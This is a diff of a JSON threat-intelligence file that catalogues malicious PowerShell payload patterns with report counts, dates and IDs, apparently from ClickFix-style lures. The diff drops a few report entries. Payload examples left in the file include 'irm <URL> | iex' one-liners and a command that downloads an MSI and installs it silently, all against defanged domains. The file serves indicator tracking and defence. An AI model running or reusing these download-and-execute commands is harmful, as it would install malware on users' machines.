@@ -104,12 +104,11 @@
   },
   {
     "Pattern": "irm '<URL>' | iex;",
-    "DistinctPayloadCount": 9,
-    "ReportCount": 9,
-    "FirstSeen": "2026-11-29T17:34:49.416000+00:00",
+    "DistinctPayloadCount": 8,
+    "ReportCount": 8,
+    "FirstSeen": "2026-11-29T21:02:44.203000+00:00",
     "LastSeen": "2026-12-03T00:54:30.447000+00:00",
     "ReportIds": [
-      "cmx24d3vs03p00omliex5fnl9",
       "cmx2bshig0c8e0omlclvljggw",
       "cmx2ksq9l0lyz0omlpbjn3lsf",
       "cmx2mnihl0p4z0omlgl218wae",
@@ -120,7 +119,6 @@
       "cmx6ue3na0dfo0omlxg47ig2w"
     ],
     "PayloadExamples": [
-      "irm 'https://clk22[.]rest/W7he4xC2xWkjrJ4z=f1563e8e79fbea82' | iex;",
       "irm 'https://fauilinga[.]icu/5knqPqgKwNSWCmSK=10e50aac582a2092' | iex;",
       "irm 'https://fauilinga[.]icu/Qm2qV3d58ln42zM1=14084a58f04b6303' | iex;",
       "irm 'https://fauilinga[.]icu/TW3cGiZqoTqkFESf=3d90dfb9639dc72d' | iex;",
@@ -569,19 +567,6 @@
     ],
     "PayloadExamples": [
       "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://stratuta[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit"
-    ]
-  },
-  {
-    "Pattern": "(irm '<URL>')|iex",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-11-29T17:38:57.424000+00:00",
-    "LastSeen": "2026-11-29T17:38:57.424000+00:00",
-    "ReportIds": [
-      "cmx24ifb703qi0oml39ea723j"
-    ],
-    "PayloadExamples": [
-      "(irm 'https://cfverification[.]com/8pchkbdes5/6d9c37787a9f985a')|iex"
     ]
   },
   {
